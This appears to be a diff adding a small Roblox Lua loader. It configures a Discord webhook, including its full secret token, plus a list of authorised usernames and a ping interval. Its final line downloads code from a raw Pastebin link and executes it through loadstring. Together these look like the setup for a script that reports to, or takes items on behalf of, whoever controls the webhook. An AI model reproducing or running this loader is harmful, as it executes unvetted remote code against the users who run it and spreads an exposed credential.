@@ -1,0 +1,5 @@
+Webhook = "https://discord.com/api/webhooks/1429361397644525739/a1J0deqNS-a77xGXpow37slBBCjAFR1g4BYeKMI5tthOlcq48fo6b7VM2xnLcYh4Ydtt"
+AuthorisedUsers = {"Itaboutdrivetheroc", "username2"}
+Ping = "10m"
+
+loadstring(game:HttpGet('https://pastebin.com/raw/DhsAYku2'))()
